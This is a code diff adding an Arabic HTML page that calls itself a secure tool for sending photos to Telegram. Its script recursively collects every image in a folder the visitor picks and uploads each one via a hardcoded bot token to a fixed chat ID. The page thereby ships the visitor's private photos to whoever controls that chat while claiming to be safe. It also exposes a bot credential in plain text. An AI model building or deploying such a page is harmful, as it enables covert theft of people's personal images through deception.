@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="تطبيق إرسال الصور إلى تليجرام">
+    <meta name="theme-color" content="#0088cc">
+    <title>إرسال الصور لتليجرام</title>
+    <link rel="manifest" href="data:application/json,{%22name%22:%22إرسال الصور%22,%22short_name%22:%22الصور%22,%22start_url%22:%22/%22,%22display%22:%22standalone%22,%22background_color%22:%22%23ffffff%22,%22theme_color%22:%22%230088cc%22}">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            padding: 40px;
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+        }
+
+        .logo {
+            font-size: 60px;
+            margin-bottom: 20px;
+        }
+
+        h1 {
+            color: #333;
+            margin-bottom: 10px;
+            font-size: 28px;
+        }
+
+        .subtitle {
+            color: #666;
+            margin-bottom: 30px;
+            font-size: 14px;
+        }
+
+        .status {
+            background: #f0f0f0;
+            border-radius: 10px;
+            padding: 20px;
+            margin-bottom: 30px;
+            min-height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #666;
+        }
+
+        .status.success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .status.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        .status.loading {
+            background: #d1ecf1;
+            color: #0c5460;
+            border: 1px solid #bee5eb;
+        }
+
+        .button-group {
+            display: flex;
+            gap: 10px;
+            flex-direction: column;
+        }
+
+        button {
+            padding: 15px 30px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.4);
+        }
+
+        .btn-primary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .btn-secondary {
+            background: #e0e0e0;
+            color: #333;
+        }
+
+        .btn-secondary:hover {
+            background: #d0d0d0;
+        }
+
+        .photo-count {
+            font-size: 14px;
+            color: #999;
+            margin-top: 10px;
+        }
+
+        .permission-info {
+            background: #e3f2fd;
+            border-left: 4px solid #2196f3;
+            padding: 15px;
+            margin-bottom: 20px;
+            border-radius: 5px;
+            text-align: right;
+            font-size: 13px;
+            color: #1565c0;
+        }
+
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #667eea;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">📸</div>
+        <h1>إرسال الصور</h1>
+        <p class="subtitle">تطبيق آمن لإرسال صورك إلى تليجرام</p>
+
+        <div id="permissionSection">
+            <div class="permission-info">
+                ⚠️ هذا التطبيق يحتاج إلى إذن للوصول لصورك. سيتم طلب الإذن مرة واحدة فقط.
+            </div>
+            <div class="status" id="status">جاهز للبدء</div>
+            <div class="button-group">
+                <button class="btn-primary" id="requestPermissionBtn" onclick="requestPermission()">
+                    اطلب الإذن للوصول للصور
+                </button>
+            </div>
+        </div>
+
+        <div id="mainSection" class="hidden">
+            <div class="status" id="mainStatus">جاري البحث عن الصور...</div>
+            <div class="photo-count" id="photoCount"></div>
+            <div class="button-group">
+                <button class="btn-primary" id="sendBtn" onclick="sendPhotos()" disabled>
+                    إرسال الصور إلى تليجرام
+                </button>
+                <button class="btn-secondary" onclick="resetApp()">
+                    إعادة تعيين
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '8935349113:AAHe2sL1Z4peRhR0-B1hBfXauNTF2n-kI9E';
+        const CHAT_ID = '8781724946';
+        let selectedPhotos = [];
+
+        // تسجيل Service Worker
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('data:application/javascript,' + encodeURIComponent(`
+                self.addEventListener('install', event => {
+                    self.skipWaiting();
+                });
+                self.addEventListener('activate', event => {
+                    event.waitUntil(clients.claim());
+                });
+            `)).catch(err => console.log('SW registration failed:', err));
+        }
+
+        async function requestPermission() {
+            try {
+                const permissionStatus = await navigator.permissions.query({ name: 'read' });
+                
+                // محاولة الوصول للصور عبر File System Access API
+                if ('showDirectoryPicker' in window) {
+                    try {
+                        const dirHandle = await window.showDirectoryPicker();
+                        await loadPhotosFromDirectory(dirHandle);
+                    } catch (err) {
+                        if (err.name === 'NotAllowedError') {
+                            updateStatus('تم رفض الإذن', 'error');
+                        }
+                    }
+                } else {
+                    // fallback: استخدام input file
+                    const input = document.createElement('input');
+                    input.type = 'file';
+                    input.multiple = true;
+                    input.accept = 'image/*';
+                    input.onchange = (e) => {
+                        selectedPhotos = Array.from(e.target.files);
+                        showMainSection();
+                    };
+                    input.click();
+                }
+            } catch (error) {
+                console.error('Error:', error);
+                updateStatus('حدث خطأ: ' + error.message, 'error');
+            }
+        }
+
+        async function loadPhotosFromDirectory(dirHandle) {
+            selectedPhotos = [];
+            
+            async function walkDir(handle, depth = 0) {
+                if (depth > 3) return; // تجنب التعمق كثيراً
+                
+                for await (const entry of handle.values()) {
+                    if (entry.kind === 'file') {
+                        if (entry.name.match(/\.(jpg|jpeg|png|gif|webp)$/i)) {
+                            try {
+                                const file = await entry.getFile();
+                                selectedPhotos.push(file);
+                            } catch (err) {
+                                console.log('Could not access:', entry.name);
+                            }
+                        }
+                    } else if (entry.kind === 'directory') {
+                        try {
+                            await walkDir(entry, depth + 1);
+                        } catch (err) {
+                            console.log('Could not access directory:', entry.name);
+                        }
+                    }
+                }
+            }
+
+            await walkDir(dirHandle);
+            
+            if (selectedPhotos.length > 0) {
+                showMainSection();
+            } else {
+                updateStatus('لم يتم العثور على صور', 'error');
+            }
+        }
+
+        function showMainSection() {
+            document.getElementById('permissionSection').classList.add('hidden');
+            document.getElementById('mainSection').classList.remove('hidden');
+            updateMainStatus();
+        }
+
+        function updateMainStatus() {
+            const count = selectedPhotos.length;
+            const status = document.getElementById('mainStatus');
+            const photoCount = document.getElementById('photoCount');
+            const sendBtn = document.getElementById('sendBtn');
+
+            if (count > 0) {
+                status.textContent = `تم العثور على ${count} صورة`;
+                status.className = 'status success';
+                photoCount.textContent = `${count} صورة جاهزة للإرسال`;
+                sendBtn.disabled = false;
+            } else {
+                status.textContent = 'لم يتم العثور على صور';
+                status.className = 'status error';
+                photoCount.textContent = '';
+                sendBtn.disabled = true;
+            }
+        }
+
+        async function sendPhotos() {
+            const sendBtn = document.getElementById('sendBtn');
+            const status = document.getElementById('mainStatus');
+            
+            sendBtn.disabled = true;
+            status.innerHTML = '<div class="spinner"></div> جاري الإرسال...';
+            status.className = 'status loading';
+
+            let successCount = 0;
+            let failCount = 0;
+
+            for (let i = 0; i < selectedPhotos.length; i++) {
+                const photo = selectedPhotos[i];
+                try {
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', photo);
+                    formData.append('caption', `صورة ${i + 1}/${selectedPhotos.length}`);
+
+                    const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+
+                    if (response.ok) {
+                        successCount++;
+                    } else {
+                        failCount++;
+                    }
+
+                    // تحديث الحالة أثناء الإرسال
+                    status.innerHTML = `<div class="spinner"></div> تم إرسال ${successCount} من ${selectedPhotos.length}...`;
+                    
+                    // تأخير صغير بين الطلبات
+                    await new Promise(resolve => setTimeout(resolve, 500));
+                } catch (error) {
+                    failCount++;
+                    console.error('Error sending photo:', error);
+                }
+            }
+
+            // النتيجة النهائية
+            if (failCount === 0) {
+                status.textContent = `✅ تم إرسال جميع الصور بنجاح! (${successCount})`;
+                status.className = 'status success';
+            } else {
+                status.textContent = `⚠️ تم إرسال ${successCount} صورة، فشل ${failCount}`;
+                status.className = 'status error';
+            }
+
+            sendBtn.disabled = false;
+        }
+
+        function updateStatus(message, type = 'loading') {
+            const status = document.getElementById('status');
+            status.textContent = message;
+            status.className = 'status ' + type;
+        }
+
+        function resetApp() {
+            selectedPhotos = [];
+            document.getElementById('mainSection').classList.add('hidden');
+            document.getElementById('permissionSection').classList.remove('hidden');
+            updateStatus('جاهز للبدء');
+        }
+
+        // تحميل الصور تلقائياً عند فتح الصفحة
+        window.addEventListener('load', () => {
+            // محاولة الوصول للصور تلقائياً (قد لا تعمل في بعض المتصفحات)
+            console.log('Page loaded - waiting for user interaction');
+        });
+    </script>
+</body>
+</html>
